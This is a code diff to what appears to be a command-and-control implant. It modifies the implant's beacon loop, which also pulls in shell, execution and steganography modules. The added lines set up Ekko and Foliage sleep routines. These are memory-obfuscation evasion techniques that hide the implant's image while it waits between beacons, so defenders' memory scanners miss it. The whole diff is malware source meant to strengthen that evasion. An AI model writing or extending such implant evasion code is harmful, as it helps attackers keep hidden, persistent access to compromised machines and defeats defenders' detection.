@@ -4,6 +4,8 @@
 #include "GetTargetInfo.h"
 #include "network/network.h"
 #include "Utils/Utils.hpp"
+#include "evasion/sleeping/sleeping.h"
+#include "evasion/sleeping/ekko.h"
 #include "execute/execute.h"
 #include "execute/steganography.h"
 #include "execute/shell.h"
@@ -333,6 +335,17 @@ void BeaconLoop(AgentConfig &cfg) {
 
     g_seed = (unsigned int)GetTickCount64();
 
+    bool ekkoReady = InitEkko();
+
+    bool sleepReady = false;
+    SelfImageInfo img = {};
+    bool useFoliage = false;
+    if (!ekkoReady) {
+        sleepReady = InitSleeping();
+        img = sleepReady ? GetSelfImageInfo() : SelfImageInfo{};
+        useFoliage = sleepReady && img.base && img.size;
+    }
+
     while (IsRunning()) {
         bool ok = sendBeacon(cfg);
 
@@ -354,7 +367,13 @@ void BeaconLoop(AgentConfig &cfg) {
             continue;
         }
 
-        interruptibleSleep(jittered);
+        if (ekkoReady && IsRunning()) {
+            EkkoSleep((DWORD)jittered);
+        } else if (useFoliage && IsRunning()) {
+            FoliageSleep((DWORD)jittered, img.base, img.size);
+        } else {
+            interruptibleSleep(jittered);
+        }
     }
 }
 
